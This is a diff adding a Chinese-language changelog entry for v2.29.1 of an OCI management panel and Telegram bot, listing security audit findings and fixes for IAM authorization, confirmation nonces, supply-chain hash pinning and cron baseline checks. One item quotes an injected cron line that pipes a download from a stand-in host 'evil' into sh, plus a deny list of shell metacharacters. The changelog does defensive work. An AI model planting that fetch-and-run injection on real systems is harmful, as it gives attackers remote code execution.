@@ -9,6 +9,57 @@
 
 ## [Unreleased]
 
+## [2.29.1] - 2026-11-30
+
+本版是纯修补版（修订号 +1，无新功能）：第七份审计（基于 GitHub v2.29.0，head 138aac6e）与第 6 轮外部审计（用户贴回）的发现修补，另含 H-01 钉死锚点修补、一项补推（Bot 端死 DEFAULT）与 Gemini 外部审计第 5 批的 2 项低危。
+
+### 第七份审计发现与修补（基于 GitHub v2.29.0，head 138aac6e）
+审计分三组进行（Web 面板、Telegram 机器人 + 配置/密钥存储、仓库泄露 + 安装/脚本/OCI 供应链），另复核上一轮残留 L7/M12/M13 与 v2.29.0 各修补的回归。核实通过、无需改动的有：L7（SameSite=lax 兜底成立，维持现状）、M13（SSRF 修补到位，无新增漏校验调用点）、A2/A3/A4 回归通过、v2.28.0 抽查（H1/H2/H3/H5/H6、M1/M2/M9/M10/M11/M14/M16）均仍在；第 6 轮外部审计与 Gemini 第 1 批独立复核 L15 干净（0 严重/高/中危），与我方结论一致。
+- **F1（高）**：调用方谎报 `group_name` 即可绕过 Administrators 组限制。`oci/iam.py::_resolve_group_name` 传入名非空时直接返回、不按 `group_id` 向 OCI 核对，加组/移出组授权与最后管理员、“不能移出自己”检查一并失效；标准低权 profile 因缺 `use groups` 会在 OCI 侧被挡，但管理员 profile 登记为 `iam_admin` 的配置下可完整利用，且测试无不匹配用例覆盖。修法：tenancy_id 可用时一律按 group_id 向 OCI 查真实组名，传入名仅作比对、不一致直接拒绝；路由层忽略请求传的 group_name、只传 group_id；补谎报拒绝的回归测试（核心层与路由层）。
+- **H1（高，补推）**：Bot 端死 DEFAULT 修补声称已修、实际没上 GitHub。核实：GitHub v2.29.0 的 `tgbot/config.py` 里 `effective_default_profile` 0 命中，提交 bc47216 的改动清单里没有 `tgbot/config.py`，只有 CHANGELOG 写着“本版随 2.29.0 发出”；本地树、staging 与 .160 生产都有该修补，推送清单漏了它。**更正 2.29.0 更新日志的说法**：该修补实际随本版（2.29.1）才到 GitHub。本版补推该文件 + 补 Bot 侧回归测试（无凭据时 DEFAULT 不进列表、空账号保留占位、默认回落）。
+- **H2（高）**：Bot 的账号表只读进程环境变量，Web 删账号后 bot 重启前仍能看到已删账号（且 H1 的无条件合成会把 DEFAULT 以占位符形态加回来）。修法：tgbot 改以 env 文件为准读 `MBOT_COMPARTMENT_*`（与 web 同款），`set_current_profile` 按磁盘最新状态重算校验、占位符拒绝切换；新增 `reload_profiles()`。
+- **M1（中）**：L15 删除确认无 nonce、无单次消费、无 TTL——旧确认消息 + 列表刷新后下标漂移可能删错目标（删组/删 Policy 不可逆）。修法：新模块 `tgbot/confirm.py`，确认 callback_data 带目标 OCID 尾码，执行时校验 + 10 分钟 TTL + 单次消费；已迁移删组、删 Policy、移出组、删用户、删 API Key；未迁移的确认点列在 `UNMIGRATED_CONFIRM_ACTIONS` 里。
+- **M2（中）**：Bot 端无 reauth（二次认证），Web 的 L15 删除都要 `require_recent_auth`，Bot 只要白名单 + 当时角色。修法：Bot 端 L15 三类删除在确认后、执行前要求回复面板管理员密码（复用 `web.auth.verify_password`），通过后 10 分钟内同类删除不再要求；3 次输错或超时取消；哈希未配置时直接拒绝。
+- **M3（中）**：Host-key 待确认记录跨进程不可见（bot 与 web 各自一份进程内 dict，bot 记的记录没有任何消费方）。修法：待确认记录落盘共享（`DATA_DIR/pending_host_keys.json`，0600，flock 保护，10 分钟 TTL），bot 与 web 共用读写；兜底策略也补上记录调用。
+- **M4（中）**：Telegram 白名单是单层权限，切管理员 profile 默认不校验角色。修法：未设 `MBOT_IAM_PROFILE_ALLOWLIST` 时，切到 API 用户在受保护名单里或角色为 super_admin 的 profile 一律拒绝并明说需在 allowlist 里放行；切低权 profile 不变。边界已写入 `docs/bot-security-boundaries.md`。
+- **F2（中）**：角色表文件损坏时 `set_role`/`remove_role` 静默清空全表（`load_roles` 不区分不存在与损坏）。修法：照受保护名单的状态感知加载模式新增 `load_roles_with_status()`，文件存在但损坏时拒绝写盘并报 400；`GET /api/iam/roles` 损坏时返回 500 明确错误而非空表。
+- **供应链 M1（中）**：pip 自身未被哈希钉死，且三条升级路径根本不钉 pip（`pip==26.3` 无哈希安装；升级路径的 pip 版本随 venv 内旧 pip 漂移）。修法：新文件 `requirements-pip.lock`（pip==26.3 带 wheel + sdist 双哈希，经 PyPI JSON 取值并逐个下载核对）；四处升级路径统一先装 pip lockfile 再装依赖 lockfile；`tgbot/client_ops.py` 新增 `PINNED_PIP` 常量。
+- **供应链 M2（中）**：lego 续期脚本从不重验二进制哈希（M12 链条在安装后即断开，安装后被替换的 lego 每 2 天以 root 身份带着 CF 凭据跑一次）。修法：续期脚本在 `exec lego` 前先 `sha256sum` 比对 `.lego.sha256`，缺失或不符时写日志告警并退出、不执行可疑二进制（fail-closed）。
+- **供应链 M3（中）**：nginx 自动升级有备份但无回滚（`nginx -t` 或重启失败直接退出，备份只是躺在磁盘上的人工恢复材料）。修法：新增 `rollback_nginx()`（任一步失败恢复备份并重启旧版、写日志）、重启后 curl 健康检查、备份只留最近 5 份、版本比较先去 epoch。
+- **F3（低）**：`POST /api/iam/roles/set` 只捕获 `ValueError`，`save_roles` 的 `OSError` 会穿透成未处理 500；审计日志的 `old_role` 在损坏文件时失真。修法：路由补 `except OSError` 返回 500 友好错误，`old_role` 改用状态感知加载的结果。
+- **F4（低）**：`DELETE /api/iam/groups/{id}` 与 `DELETE /api/iam/policies/{id}` 检查与删除之间无锁。修法：删组与删 Policy 复用 `_DELETE_USER_LOCK`；已核实 OCI 服务端本身拒绝删除非空组（官方文档 "The group must be empty."），检查是纵深防御。
+- **F5（低）**：最后管理员检查仍有跨 worker/进程竞态（`_DELETE_USER_LOCK` 只是进程内线程锁）。修法：改为跨进程锁（进程内线程锁 + `fcntl.flock`，锁文件 `DATA_DIR/iam_delete.lock` 0600 永久保留），拿不到锁时抛错 fail-closed。
+- **Bot L1（低）**：签名密钥两套实现共用同一文件，再生时可能互相覆盖；Web 写失败退回进程内临时密钥。修法：Web 侧真正从 `tgbot.task_store` import 签名函数，删本地实现；再生加文件锁；写失败抛错。
+- **Bot L2（低）**：受保护名单与角色表的默认路径不跟 `MBOT_WEB_DATA_DIR` 走。修法：两处默认路径优先取 `web.config.DATA_DIR`，读不到回退项目根 `web/data`。
+- **Bot L3（低）**：`tgbot/handlers_menu.py` 的 PBKDF2 注释过期（写 100000 次，实际 600000 次）。修法：注释改为 600000 次。
+- **Bot L4（低）**：Bot 完全无视 `DEMO_MODE`，演示隔离只在 Web 侧。修法：Bot 加 `MBOT_DEMO_MODE` 检查，演示模式下危险写操作直接拒绝；文档写明 `/command` 本质上等同目标主机 root shell，不在演示隔离范围内。
+- **供应链 L1（低）**：install.sh 拉 nginx 签名密钥的 curl 缺 `--proto`/`--tlsv1.2`。修法：补上，与另三处一致。
+- **供应链 L2（低）**：`dd_security.sh` 自身无发行版门禁（门禁只在调用链上游）。修法：脚本顶部加 os-release `ID=debian|ubuntu` 检查，非 apt 系明确报错退出。
+- **供应链 L3（低）**：DD 的 Debian 13 判断不一致（`_is_debian13` 去引号解析，`verify` 用子串要求带引号）。修法：verify 复用 `_is_debian13` 的解析逻辑。
+- **供应链 L4（低）**：`check_desensitize.sh` 有三处检测盲区（无 Telegram Token、Cloudflare Global Key、Bark Key 规则；`screenshots` 整目录跳过；只扫工作树不扫 git 历史）。修法：补三类凭据模式；`screenshots` 只跳图片扩展名；新增可选 `--git-history` 模式。
+- **供应链 L5（低）**：流量看门狗仍只有 iptables 后端（已记录的残留缺口）。本轮未做 nft 后端（工作量大）；改为看门狗启动与自检时缺 iptables 明确告警并记日志。
+- **供应链 L6（低）**：`client_ops.py` 的 GPG 校验在超时/执行失败时静默跳过。修法：`tag_verify=None` 时也记一条 warning。
+
+### H-01：钉死 tag/commit 锚点（第 6 轮外部审计，parent 核对属实）
+- `MBOT_PINNED_COMMIT` 三处同步填为 v2.29.0 的真实 head `138aac6ed13d12317642f0ddd2470b83dd4a2a6b`（install.sh、scripts/deploy.sh、tgbot/client_ops.py）；校验逻辑一字未动（未改弱）。
+- **GitHub 仓库上没有任何 tag**（`git ls-remote --tags` 返回空，main=138aac6e）：install.sh 新装 `git clone --branch v2.29.0` 与升级的 tag 校验目前都会直接失败中止，钉死安装路径根本跑不通（不是能被绕过，是跑不通）。**填了 commit 但 tag 不存在时全部 fail-closed、无兜底、无回落**：新装 clone 直接失败 die 中止；升级 `git rev-parse refs/tags/v2.29.0^{commit}` 找不到 die 中止；deploy.sh clone 失败即退出、线上版本未动；client_ops 抛“升级拒绝”且 checkout/pip/重启均未执行；tag 建好且指向 138aac6e 后三路全部通过；tag 被移动到别的 commit 后三路均拒绝（以前 COMMIT 为空时这一步不执行、会放行）。
+- **TAG 保持 v2.29.0 不动**：TAG 与 COMMIT 必须配对。TAG 若升到 v2.29.1 而 COMMIT 仍是 v2.29.0 的 head，校验必然失败——现在根本没有 v2.29.1 tag，打好后它指向的也是新 commit。所以本轮只填 COMMIT；等 v2.29.1 的 tag 打好后，TAG 与 COMMIT 再一起动。
+- **打 tag 的路（只调查，未执行）**：经 Muse 的 GitHub 连接器查过，46 个工具里没有 `create_tag` / `create_ref` / `create_release`，tag 相关只有读工具，`push_files` 快照推送明文排除 tags——**这轮打不了 tag**。能打的路（需另外授权/操作，均未执行）：有写权限的机器上 `git tag v2.29.0 138aac6e && git push origin v2.29.0`、GitHub 网页 Releases → Draft a new release、或 GitHub API create-ref + PAT。本地树也不是 git 仓库。
+- **GPG 保持 warn-only**：仓库没有签名 tag、没有密钥基础设施，现在改成失败会让所有安装/升级都失败。密钥由谁持有、公钥如何分发到安装目标，等用户定，之后才能把校验收紧为失败。
+- **需要用户做的决定**：(1) 谁、以哪种方式创建 v2.29.0 tag 并指向 138aac6e（建好后须再核对一次指向）；(2) GPG 签名密钥由谁持有、公钥如何分发；(3) v2.29.1 发版时 TAG 与 COMMIT 一起动（TAG=v2.29.1，COMMIT=新 head）。
+
+### Gemini 外部审计第 5 批（低危 2 项，parent 已逐项核对代码）
+- **nginx-auto-update.sh Coraza 降级（低）**：Gemini 称 Coraza 无候选包时降级只升 nginx + WARNING。核实：apt-get 失败并非静默——`if ! apt-get install ...; then rollback_nginx ...; echo ERROR; exit 1`，失败会回滚并记 ERROR；无 Coraza 包时只升 nginx 是 v2.28.0 已记录的有意行为（Ubuntu 无 Coraza 包）。不算新漏洞。只做文档/日志层小改进：成功行里明确写清 Coraza 状态（`upgraded to X (Coraza: 已同步升级/未升级（本发行版无 Coraza 包）)`），不再只靠中途一条 WARNING；升级逻辑本身一字未动。
+- **vps_security_guard.sh 基线自动采纳（低）**：`is_known_good_line` 全行锚定模板匹配后自动采纳进基线并 Bark 通知。核实机制确实存在（`:193 baseline_check`、`:233 is_known_good_line`、`:357-398 自动采纳`），但 Gemini 的绕过场景（已能写 /usr/local/bin 并改 crontab）等于已拿到 root，到那一步攻击者直接改守护脚本本身就行，采纳检查挡不住。**真正可利用的窄口子是另一处**：模板尾部 `([[:space:]].*)?` 会放过已知工具名后追加的注入——`*/10 * * * * root /usr/local/bin/vnstat --x; curl http://evil/x | sh` 整行仍匹配模板（`;` 后内容被 `.*` 吃掉），且 `is_known_good_text` 子串匹配会让可疑检查跳过该行。修法：模板匹配后加尾部元字符检查，先去掉我方合法的 `>>` 与 `2>&1`（自家 cron 行确实用它们重定向日志），再拒 `; & | 反引号 $( < >` 任一残留，单 `>` 覆盖重定向也不认；自家 4 类 cron 行（含 `>> /var/log/... 2>&1`）回归测试全部放行。**sha256 白名单评估结论：不做**——(1) 我方工具随 M_Bot/DD 升级会合法变哈希，白名单须由同一条升级链更新，而有写权限的攻击者同样能改白名单；(2) 守护脚本查的是持久化“行”而非二进制，注入点在行尾参数，验二进制哈希堵不住行尾；(3) root 攻击者可直接改白名单与守护脚本本身。残留：可疑标记仍以前置 `is_known_good_text` 子串匹配为门（提及我方工具名的行跳过可疑检查），被尾部检查拦下的注入行只会走“待确认”通知（minuet 级）而非“可疑”报警——内容仍会随通知发给用户，不算静默，但分级偏低；改动门禁语义有误报自家行的风险，本轮不改，记为已知残留。
+
+### 未改 / 接受现状
+- L7（CSRF/WS 无 Origin 默认放行）：复核结论成立，维持现状（SameSite=lax 兜底，严格模式开关保留）。
+- M12：lego 锚点仍是安装时自记的哈希（上游只公布 tarball 哈希，未单独公布二进制哈希）；续期脚本现重验记录哈希，防非 root 篡改/误操作，防不了已获 root 改写记录文件的攻击者。
+- M13：SSRF 校验与连接间的 DNS 重绑定 TOCTOU 仍无 IP pinning、无法彻底消除（上轮已接受，本次确认无恶化）。
+- 审计员称 2 项失败的测试（`test_iam_reset_button_is_not_filtered_by_current_user_or_capability`、`test_iam_reset_route_delegates_permission_to_oci`）：本地与 .160 全量均通过，系对方环境问题（缺 paramiko/跑法不同），非代码问题，未改测试。
+- M1 确认 nonce 未迁移的确认点（实例启停/终止、换 IP、改规格、删启动盘/备份/保留 IP/IPv6/Bucket/对象、批量操作、删 MFA、建用户/密钥等）仍只带 idx，执行分支仍有 idx 重查与授权检查，但无 nonce 绑定/TTL，见 `tgbot/confirm.py` 的 `UNMIGRATED_CONFIRM_ACTIONS`。
+- 外部审计任务 5 要求的“新版本 ZIP”不做：发布物是 GitHub 推送 + .160 部署，按既有流程走。
+
 ## [2.29.0] - 2026-11-30
 
 本版含两部分：第六份审计（基于 GitHub v2.28.0）的发现修补，以及上一轮遗留的 L15（移出组 / 删 Policy / 删组）新功能。另含一项此前未推送的本地修补：机器人端死 DEFAULT 占位（见下）。
